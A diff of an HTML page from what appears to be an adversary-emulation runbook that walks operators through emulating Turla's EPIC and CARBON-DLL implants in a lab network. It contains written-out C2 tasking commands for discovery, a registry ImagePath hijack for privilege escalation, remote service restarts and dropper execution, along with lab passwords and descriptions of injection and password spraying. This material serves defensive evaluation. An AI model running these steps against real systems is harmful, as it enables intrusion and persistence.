 <li><a href="https://community.broadcom.com/symantecenterprise/communities/community-home/librarydocuments/viewdocument?DocumentKey=4501a782-fd84-4f44-a231-ee2a3e838c39&amp;CommunityKey=1ecf5f55-9545-44d6-b0f4-4e4a7f5f5e68&amp;tab=librarydocuments">https://community.broadcom.com/symantecenterprise/communities/community-home/librarydocuments/viewdocument?DocumentKey=4501a782-fd84-4f44-a231-ee2a3e838c39&amp;CommunityKey=1ecf5f55-9545-44d6-b0f4-4e4a7f5f5e68&amp;tab=librarydocuments</a></li>
 <li><a href="https://www.govcert.ch/downloads/whitepapers/Report_Ruag-Espionage-Case.pdf">https://www.govcert.ch/downloads/whitepapers/Report_Ruag-Espionage-Case.pdf</a></li>
 </ul>
 <br>
-<doc-anchor-target id="step-2---establish-initial-access">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#step-2---establish-initial-access">#</doc-anchor-trigger>
-        <span>Step 2 - Establish Initial Access</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
+<h2 id="step-2---establish-initial-access">Step 2 - Establish Initial Access</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
 <p>Step 2 emulates Turla establishing initial access and performing initial
 discovery on the first host.</p>
 <p>Eventually, Gunter logs off for the day and logs back in the next day,
 executing the persistence mechanism for the EPIC implant.</p>
-<p>When executed, the <code v-pre>mxs_installer.exe</code> will inject EPIC&#x27;s guard DLL into
-<code v-pre>explorer.exe</code>. After EPIC&#x27;s guard DLL has been established, it will search for
-processes that are typically internet enabled (e.g. <code v-pre>iexplore.exe</code>,
-<code v-pre>msedge.exe</code>, or <code v-pre>firefox.exe</code>) and inject an embedded worker DLL. If the
+<p>When executed, the <code translate="no" v-pre>mxs_installer.exe</code> will inject EPIC&#x27;s guard DLL into
+<code translate="no" v-pre>explorer.exe</code>. After EPIC&#x27;s guard DLL has been established, it will search for
+processes that are typically internet enabled (e.g. <code translate="no" v-pre>iexplore.exe</code>,
+<code translate="no" v-pre>msedge.exe</code>, or <code translate="no" v-pre>firefox.exe</code>) and inject an embedded worker DLL. If the
 process containing EPIC&#x27;s worker DLL is killed, EPIC&#x27;s guard DLL will
 search for processes again and re-inject the worker DLL.</p>
 <p>EPIC&#x27;s worker DLL will perform user enumeration and several host discovery
 commands automatically after injection. The output is then written
-to a log file at <code v-pre>%TEMP%\~D723574.tmp</code>. EPIC then bzip2 compresses and base64
+to a log file at <code translate="no" v-pre>%TEMP%\~D723574.tmp</code>. EPIC then bzip2 compresses and base64
 encodes the data before sending the data in an HTTP request to the hardcoded
 proxy server.</p>
 <p>The C2 server responds with a UUID for EPIC to save for future communications.
@@ -377,14 +337,12 @@ This and all future communications between the C2 server and EPIC are bzip
 compressed, AES encrypted, and base64 encoded. The AES session key is RSA
 encrypted and packaged with the data in the HTTP request.</p>
 <hr>
-<doc-anchor-target id="-procedures-1">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-1">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x2B55;</span> Close out of all tabs and sign out of the RDP session to <code v-pre>hobgoblin (10.20.20.102)</code> as <code v-pre>Gunter</code>.</p>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Wait 2 minutes and then re-RDP to <code v-pre>hobgoblin (10.20.20.102)</code> as <code v-pre>Gunter</code>:</p>
+<h3 id="-procedures-1"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
+<p><span class="docs-emoji">&#x2B55;</span> Close out of all tabs and sign out of the RDP session to <code translate="no" v-pre>hobgoblin (10.20.20.102)</code> as <code translate="no" v-pre>Gunter</code>.</p>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Wait 2 minutes and then re-RDP to <code translate="no" v-pre>hobgoblin (10.20.20.102)</code> as <code translate="no" v-pre>Gunter</code>:</p>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| skt\Gunter  | Password1! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -401,20 +359,16 @@ encrypted and packaged with the data in the HTTP request.</p>
 </tbody>
 </table>
 </div>
+</retype-table>
 <ul>
-<li>Open Microsoft Edge and browse to <code v-pre>https://brieftragerin.skt.local/owa</code>.</li>
+<li>Open Microsoft Edge and browse to <code translate="no" v-pre>https://brieftragerin.skt.local/owa</code>.</li>
 </ul>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> <strong>Set a timer for 2 minutes</strong> then switch to your Kali control server terminal and
 confirm that a new implant has registered and the automated discovery output has been returned in
 the server log.</p>
 <p><strong>NOTE:</strong> The injector will wait <strong>2 minutes</strong>, before injecting EPIC&#x27;s Guard DLL into explorer.exe and,
 subsequently, EPIC&#x27;s worker DLL into Microsoft Edge.</p>
-<doc-anchor-target id="moyai-source-code-1">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-1">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-1"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li><a href="../../../resources/epic/defense-evasion/reflective_injector/reflective_injector/">EPIC Injector</a>
 <ul>
@@ -445,12 +399,7 @@ subsequently, EPIC&#x27;s worker DLL into Microsoft Edge.</p>
 </ul>
 </li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-1">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-1">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-1"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
 <li><a href="https://www.govcert.ch/downloads/whitepapers/Report_Ruag-Espionage-Case.pdf">https://www.govcert.ch/downloads/whitepapers/Report_Ruag-Espionage-Case.pdf</a></li>
 <li><a href="https://securelist.com/analysis/publications/65545/the-epic-turla-operation/">https://securelist.com/analysis/publications/65545/the-epic-turla-operation/</a></li>
@@ -459,50 +408,42 @@ subsequently, EPIC&#x27;s worker DLL into Microsoft Edge.</p>
 <li><a href="https://recon.cx/2018/brussels/resources/slides/RECON-BRX-2018-Visiting-The-Snake-Nest.pdf">https://recon.cx/2018/brussels/resources/slides/RECON-BRX-2018-Visiting-The-Snake-Nest.pdf</a></li>
 </ul>
 <br>
-<doc-anchor-target id="step-3---discovery-and-privilege-escalation">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#step-3---discovery-and-privilege-escalation">#</doc-anchor-trigger>
-        <span>Step 3 - Discovery and Privilege Escalation</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
+<h2 id="step-3---discovery-and-privilege-escalation">Step 3 - Discovery and Privilege Escalation</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
 <p>Step 3 emulates Turla performing additional discovery using EPIC and privilege
 escalation by abusing weak registry permissions.</p>
 <p>Once C2 communications have been established between EPIC and the C2 via the
 proxy server, initial network enumeration is performed on the first host
 where information about the host device, local and domain groups, and network
 configurations is collected.</p>
-<p>At this point, the domain controller <code v-pre>bannik (10.20.10.9)</code> and several domain
-administrator accounts, including <code v-pre>frieda</code>, are discovered. A custom service is
+<p>At this point, the domain controller <code translate="no" v-pre>bannik (10.20.10.9)</code> and several domain
+administrator accounts, including <code translate="no" v-pre>frieda</code>, are discovered. A custom service is
 also discovered.</p>
 <p>Next, additional enumeration of the registry is performed and a weak registry
-permission for the service <code v-pre>ViperVPN</code> is discovered and the binary path is
+permission for the service <code translate="no" v-pre>ViperVPN</code> is discovered and the binary path is
 modified to perform privilege escalation.</p>
 <p>Eventually the service is restarted manually by a domain admin from the domain
 controller to emulate the service being restarted via machine reboot. When the service restarts,
 EPIC will be executed with SYSTEM level privileges.</p>
 <p>Note that since this domain admin login is part of a whitecarded service restart,
 we will not be using this logon session for subsequent activity.</p>
-<doc-anchor-target id="-procedures-2">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-2">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="-procedures-2"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
 <ul>
-<li><p>Within your Kali control server terminal window, right click and select &quot;Split Terminal Horizontally&quot;. Be careful not to terminate the control server.</p>
+<li>
+<p>Within your Kali control server terminal window, right click and select &quot;Split Terminal Horizontally&quot;. Be careful not to terminate the control server.</p>
 </li>
-<li><p>In your lower terminal tab, copy and paste the first set of discovery commands:</p>
+<li>
+<p>In your lower terminal tab, copy and paste the first set of discovery commands:</p>
 </li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-2-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">cd /opt/day1/turla/Resources/control_server
 ./evalsC2client.py --set-task 218780a0-870e-480e-b2c5dc 'exe | net group &quot;Domain Admins&quot; /domain &amp;&amp; net group &quot;Domain Computers&quot; /domain &amp;&amp; net group &quot;Domain Controllers&quot; /domain &amp;&amp; tasklist /svc'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li><span class="docs-emoji">&#x2757;</span> Verify that the <code v-pre>ViperVPNSvc</code> service shows up in the tasklist output towards the end.</li>
+<li><span class="docs-emoji">&#x2757;</span> Verify that the <code translate="no" v-pre>ViperVPNSvc</code> service shows up in the tasklist output towards the end.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-2-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">grep 'ViperVPNSvc' logs.txt -i</code></pre>
 </doc-codeblock></div>
 <ul>
@@ -518,21 +459,23 @@ we will not be using this logon session for subsequent activity.</p>
 </doc-codeblock></div>
 </blockquote>
 </li>
-<li><p>Wait 1 minute before tasking the next command to query the service and who can access it:</p>
-</li>
+<li>Wait 1 minute before tasking the next command to query the service and who can access it:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-2-code-3" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 218780a0-870e-480e-b2c5dc 'exe | reg query HKLM\SYSTEM\CurrentControlSet\Services\ViperVPNSvc &amp;&amp; powershell &quot;$(Get-Acl -Path HKLM:\SYSTEM\CurrentControlSet\Services\ViperVPNSvc).Access&quot;'</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Wait 1 minute before tasking EPIC to modify the misconfigured ViperVPNSvc service to use our implant to execute:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-2-code-4" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 218780a0-870e-480e-b2c5dc 'exe | reg add &quot;HKLM\system\currentcontrolset\services\ViperVPNSvc&quot; /t REG_EXPAND_SZ /v ImagePath /d &quot;cmd.exe /c %TEMP%\mxs_installer.exe&quot; /f'</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Wait 1 minute before switching to your RDP session to <code v-pre>hobgoblin (10.20.20.102)</code>. Minimize (do not close) the <code v-pre>hobgoblin (10.20.20.102)</code> RDP
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Wait 1 minute before switching to your RDP session to <code translate="no" v-pre>hobgoblin (10.20.20.102)</code>. Minimize (do not close) the <code translate="no" v-pre>hobgoblin (10.20.20.102)</code> RDP
 window.</p>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> RDP into <code v-pre>bannik (10.20.10.9)</code>, as <code v-pre>Frieda</code>:</p>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> RDP into <code translate="no" v-pre>bannik (10.20.10.9)</code>, as <code translate="no" v-pre>Frieda</code>:</p>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| skt\Frieda  | Password3! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -549,30 +492,28 @@ window.</p>
 </tbody>
 </table>
 </div>
+</retype-table>
 <ul>
-<li><p>Close any spurious windows.</p>
+<li>
+<p>Close any spurious windows.</p>
 </li>
-<li><p>Open up an administrative Powershell session and run the following commands to remotely restart the service:</p>
+<li>
+<p>Open up an administrative Powershell session and run the following commands to remotely restart the service:</p>
 </li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-2-code-5" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-powershell"><code v-pre class="language-powershell">sc.exe \\hobgoblin stop ViperVPNSvc
 sc.exe \\hobgoblin start ViperVPNSvc</code></pre>
 </doc-codeblock></div>
 <p><span class="docs-emoji">&#x2139;&#xFE0F;</span> Starting the ViperVPN service should take at least 30 seconds and eventually
-result in an error <code v-pre>[SC] StartService FAILED 1053</code>. The EPIC injector will wait
-an additional 2 minutes before performing injection. If the <code v-pre>[SC] StartService FAILED 1053</code> error occurs in less than 10 seconds and/or you don&#x27;t receive a
+result in an error <code translate="no" v-pre>[SC] StartService FAILED 1053</code>. The EPIC injector will wait
+an additional 2 minutes before performing injection. If the <code translate="no" v-pre>[SC] StartService FAILED 1053</code> error occurs in less than 10 seconds and/or you don&#x27;t receive a
 new session, contact your Evals lead.</p>
 <ul>
-<li>Wait 1 minute and then <span class="docs-emoji">&#x2B55;</span> sign out of your RDP session to <code v-pre>bannik (10.20.10.9)</code> as <code v-pre>Frieda</code></li>
+<li>Wait 1 minute and then <span class="docs-emoji">&#x2B55;</span> sign out of your RDP session to <code translate="no" v-pre>bannik (10.20.10.9)</code> as <code translate="no" v-pre>Frieda</code></li>
 </ul>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Switch to your Kali attack station and confirm that a new elevated implant has registered.</p>
-<doc-anchor-target id="moyai-source-code-2">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-2">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-2"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li>EPIC
 <ul>
@@ -581,24 +522,14 @@ new session, contact your Evals lead.</p>
 </ul>
 </li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-2">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-2">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-2"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
 <li><a href="https://securelist.com/the-epic-turla-operation/65545/">https://securelist.com/the-epic-turla-operation/65545/</a></li>
 <li><a href="https://www.welivesecurity.com/wp-content/uploads/2018/01/ESET_Turla_Mosquito.pdf">https://www.welivesecurity.com/wp-content/uploads/2018/01/ESET_Turla_Mosquito.pdf</a></li>
 </ul>
 <br>
-<doc-anchor-target id="step-4---persistence">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#step-4---persistence">#</doc-anchor-trigger>
-        <span>Step 4 - Persistence</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
+<h2 id="step-4---persistence">Step 4 - Persistence</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
 <p>Step 4 emulates Turla deploying and installing CARBON-DLL as a second stage
 malware onto Gunter&#x27;s workstation in order to maintain persistence. CARBON-DLL,
 a variant of CARBON relying on DLLs and asymmetric encryption, will inject an auxiliary
@@ -607,55 +538,64 @@ to establish C2 communications via a redirector using HTTP requests. Once this c
 channel is created, the malware will run a few discovery commands on Gunter’s
 device.</p>
 <p>The CARBON-DLL installer will create the following subdirectories in
-<code v-pre>C:\Program Files\Windows NT</code> for tasking-related files and output:</p>
+<code translate="no" v-pre>C:\Program Files\Windows NT</code> for tasking-related files and output:</p>
 <ul>
-<li><code v-pre>C:\Program Files\Windows NT\2028</code></li>
-<li><code v-pre>C:\Program Files\Windows NT\0511</code></li>
-<li><code v-pre>C:\Program Files\Windows NT\Nlts</code></li>
+<li><code translate="no" v-pre>C:\Program Files\Windows NT\2028</code></li>
+<li><code translate="no" v-pre>C:\Program Files\Windows NT\0511</code></li>
+<li><code translate="no" v-pre>C:\Program Files\Windows NT\Nlts</code></li>
 </ul>
 <p>The CARBON-DLL installer will drop the following files to disk:</p>
 <ul>
-<li>CAST-128 encrypted configuration file to
-<code v-pre>%programfiles%\Windows NT\setuplst.xml</code></li>
-<li>Loader DLL to <code v-pre>%systemroot%\System32\mressvc.dll</code></li>
-<li>Orchestrator DLL to <code v-pre>%programfiles%\Windows NT\MSSVCCFG.dll</code></li>
-<li>Communications library DLL to <code v-pre>%programfiles%\Windows NT\msxhlp.dll</code></li>
+<li>
+<p>CAST-128 encrypted configuration file to
+<code translate="no" v-pre>%programfiles%\Windows NT\setuplst.xml</code></p>
+</li>
+<li>
+<p>Loader DLL to <code translate="no" v-pre>%systemroot%\System32\mressvc.dll</code></p>
+</li>
+<li>
+<p>Orchestrator DLL to <code translate="no" v-pre>%programfiles%\Windows NT\MSSVCCFG.dll</code></p>
+</li>
+<li>
+<p>Communications library DLL to <code translate="no" v-pre>%programfiles%\Windows NT\msxhlp.dll</code></p>
+</li>
 </ul>
-<p>After successful file writes, the CARBON-DLL installer will create the <code v-pre>WinSys Restore Service</code>
-service, written as <code v-pre>WinResSvc</code>, to execute the loader DLL.</p>
+<p>After successful file writes, the CARBON-DLL installer will create the <code translate="no" v-pre>WinSys Restore Service</code>
+service, written as <code translate="no" v-pre>WinResSvc</code>, to execute the loader DLL.</p>
 <p>The CARBON-DLL installer then performs two registry writes to make sure that
 the service can find the loader DLL and that the service will run under
-<code v-pre>svchost</code>:</p>
+<code translate="no" v-pre>svchost</code>:</p>
 <ol>
-<li><p>The loader DLL path is written to registry key
-<code v-pre>HKLM:\SYSTEM\CurrentControlSet\services\WinResSvc\Parameters</code> under the
-<code v-pre>ServiceDll</code> value</p>
+<li>
+<p>The loader DLL path is written to registry key
+<code translate="no" v-pre>HKLM:\SYSTEM\CurrentControlSet\services\WinResSvc\Parameters</code> under the
+<code translate="no" v-pre>ServiceDll</code> value</p>
 </li>
-<li><p>The service is written to registry key
-<code v-pre>HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Svchost</code> under the
-<code v-pre>WinSysRestoreGroup</code> value</p>
+<li>
+<p>The service is written to registry key
+<code translate="no" v-pre>HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Svchost</code> under the
+<code translate="no" v-pre>WinSysRestoreGroup</code> value</p>
 </li>
 </ol>
 <p>Once the service is set up, the CARBON-DLL installer will start the service
 before terminating its own execution.</p>
-<p>On service execution, the loader DLL <code v-pre>mressvc.dll</code> will run under <code v-pre>svchost</code> and
-execute the orchestrator DLL <code v-pre>MSSVCCFG.dll</code>. The orchestrator DLL will then
-inject the communications library DLL <code v-pre>msxhlp.dll</code> into processes typically
+<p>On service execution, the loader DLL <code translate="no" v-pre>mressvc.dll</code> will run under <code translate="no" v-pre>svchost</code> and
+execute the orchestrator DLL <code translate="no" v-pre>MSSVCCFG.dll</code>. The orchestrator DLL will then
+inject the communications library DLL <code translate="no" v-pre>msxhlp.dll</code> into processes typically
 using HTTP, such as Internet Explorer. Several configuration, logging, and
-tasking files are dropped in <code v-pre>C:\Program Files\Windows NT</code>.</p>
+tasking files are dropped in <code translate="no" v-pre>C:\Program Files\Windows NT</code>.</p>
 <hr>
-<doc-anchor-target id="-procedures-3">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-3">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code v-pre>hobgoblin (10.20.20.102)</code> as <code v-pre>Gunter</code></p>
+<h3 id="-procedures-3"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code translate="no" v-pre>hobgoblin (10.20.20.102)</code> as <code translate="no" v-pre>Gunter</code></p>
 <ul>
-<li><p>Ensure you have a Microsoft Edge window open with OWA. If not:</p>
+<li>
+<p>Ensure you have a Microsoft Edge window open with OWA. If not:</p>
 <ul>
-<li>Open up Microsoft Edge and browse to <code v-pre>https://brieftragerin.skt.local/owa</code>. Login:</li>
+<li>Open up Microsoft Edge and browse to <code translate="no" v-pre>https://brieftragerin.skt.local/owa</code>. Login:</li>
 </ul>
+<retype-table copy-text="| Username   | Password |
+  | :--------: | :---------------: |
+  | skt\Gunter  | Password1! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -672,36 +612,34 @@ tasking files are dropped in <code v-pre>C:\Program Files\Windows NT</code>.</p>
 </tbody>
 </table>
 </div>
+</retype-table>
 </li>
 </ul>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Switch back to your Kali terminal and task the SYSTEM level EPIC implant to download the CARBON-DLL installer:</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-3-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 51515228-8a7b-4226-e6e3f4 'name | C:\Windows\System32\WinResSvc.exe | dropper.exe'</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Once the download has completed successfully, wait 1 minute and then task the EPIC implant to execute the CARBON-DLL installer:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-3-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 51515228-8a7b-4226-e6e3f4 'exe | C:\Windows\System32\WinResSvc.exe'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li><p>CARBON-DLL should inject into the Microsoft Edge process and beacon back to the C2 server. Check that there is a new Carbon implant session registered  with the C2 server</p>
+<li>
+<p>CARBON-DLL should inject into the Microsoft Edge process and beacon back to the C2 server. Check that there is a new Carbon implant session registered  with the C2 server</p>
 <ul>
 <li><span class="docs-emoji">&#x1F4F7;</span> - upload a screenshot of the new implant session.</li>
 </ul>
 </li>
-<li><p>Wait 1 minute and then task the Carbon implant to execute some discovery commands:</p>
+<li>
+<p>Wait 1 minute and then task the Carbon implant to execute some discovery commands:</p>
 </li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-3-code-3" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 9b5ef515 '{&quot;id&quot;: 0, &quot;cmd&quot;: &quot;whoami&quot;}'</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="moyai-source-code-3">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-3">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-3"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li><a href="../../../resources/carbon/carboninstaller/">CARBON-DLL installer</a>
 <ul>
@@ -733,35 +671,25 @@ tasking files are dropped in <code v-pre>C:\Program Files\Windows NT</code>.</p>
 </ul>
 </li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-3">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-3">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-3"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
 <li><a href="https://www.welivesecurity.com/2017/03/30/carbon-paper-peering-turlas-second-stage-backdoor/">https://www.welivesecurity.com/2017/03/30/carbon-paper-peering-turlas-second-stage-backdoor/</a></li>
 <li><a href="https://www.ncsc.admin.ch/ncsc/en/home/dokumentation/berichte/fachberichte/technical-report_apt_case_ruag.html">https://www.ncsc.admin.ch/ncsc/en/home/dokumentation/berichte/fachberichte/technical-report_apt_case_ruag.html</a></li>
 <li><a href="https://www.gdata.pt/blog/2015/01/23926-analysis-of-project-cobra">https://www.gdata.pt/blog/2015/01/23926-analysis-of-project-cobra</a></li>
 </ul>
 <br>
-<doc-anchor-target id="step-5---lateral-movement-to-domain-controller">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#step-5---lateral-movement-to-domain-controller">#</doc-anchor-trigger>
-        <span>Step 5 - Lateral Movement to Domain Controller</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
+<h2 id="step-5---lateral-movement-to-domain-controller">Step 5 - Lateral Movement to Domain Controller</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
 <p>Step 5 emulates Turla laterally moving to the domain controller by conducting
 password spraying to retrieve a domain admin&#x27;s credentials to the domain
 controller and using a scheduled task to gain execution on the domain
 controller.</p>
 <p>CARBON-DLL downloads a batch script which uses sprays several of the discovered
 domain admin accounts with weak passwords, one of which successfully mounts the
-<code v-pre>C:\</code> drive of the domain controller.</p>
+<code translate="no" v-pre>C:\</code> drive of the domain controller.</p>
 <p>In preparation for lateral movement, CARBON-DLL downloads a second copy of
-its installer and moves it to the <code v-pre>System32</code> directory of the domain controller.
-Then, the <code v-pre>Customer Experience Improvement Program</code>&#x27;s <code v-pre>Consolidator</code> scheduled
+its installer and moves it to the <code translate="no" v-pre>System32</code> directory of the domain controller.
+Then, the <code translate="no" v-pre>Customer Experience Improvement Program</code>&#x27;s <code translate="no" v-pre>Consolidator</code> scheduled
 task is modified to execute the CARBON-DLL installer.</p>
 <p>Lastly, CARBON-DLL sends a request to run the modified scheduled task,
 achieving lateral movement to and execution on the domain controller.</p>
@@ -770,22 +698,20 @@ process as part of legitimate user activity, which the new CARBON-DLL implant
 injects into to begin kicking off its communication with the C2 server.</p>
 <p>Rather than communicate directly to the C2 redirector over HTTP, the new CARBON-DLL
 implant uses peer-to-peer communication over named pipes through the first
-CARBON-DLL implant on <code v-pre>hobgoblin (10.20.20.102)</code>. Discovery commands are then executed,
+CARBON-DLL implant on <code translate="no" v-pre>hobgoblin (10.20.20.102)</code>. Discovery commands are then executed,
 leading to the identification of an Apache web server and the workstation for
-the administrator of the Apache server, <code v-pre>Adalwolfa</code>.</p>
-<p>Peer-to-peer communication will occur over the <code v-pre>dsnap</code> named pipe on both participating hosts.</p>
+the administrator of the Apache server, <code translate="no" v-pre>Adalwolfa</code>.</p>
+<p>Peer-to-peer communication will occur over the <code translate="no" v-pre>dsnap</code> named pipe on both participating hosts.</p>
 <hr>
-<doc-anchor-target id="-procedures-4">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-4">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code v-pre>hobgoblin (10.20.20.102)</code> as
-<code v-pre>Gunter</code>. Minimize (do not close) the <code v-pre>hobgoblin (10.20.20.102)</code> RDP window.</p>
+<h3 id="-procedures-4"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code translate="no" v-pre>hobgoblin (10.20.20.102)</code> as
+<code translate="no" v-pre>Gunter</code>. Minimize (do not close) the <code translate="no" v-pre>hobgoblin (10.20.20.102)</code> RDP window.</p>
 <ul>
-<li>Start a new RDP session to <code v-pre>bannik (10.20.10.9)</code> as <code v-pre>Frieda</code>:</li>
+<li>Start a new RDP session to <code translate="no" v-pre>bannik (10.20.10.9)</code> as <code translate="no" v-pre>Frieda</code>:</li>
 </ul>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| skt\Frieda  | Password3! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -802,22 +728,25 @@ the administrator of the Apache server, <code v-pre>Adalwolfa</code>.</p>
 </tbody>
 </table>
 </div>
+</retype-table>
 <ul>
-<li><p>Close any spurious windows</p>
+<li>
+<p>Close any spurious windows</p>
 </li>
-<li><p>Open up Microsoft Edge (search for <code v-pre>Edge</code> if not in toolbar, <strong>do not use Edge Beta</strong>), decline all first-run start up options, and browse to <code v-pre>https://brieftragerin.skt.local/owa</code></p>
+<li>
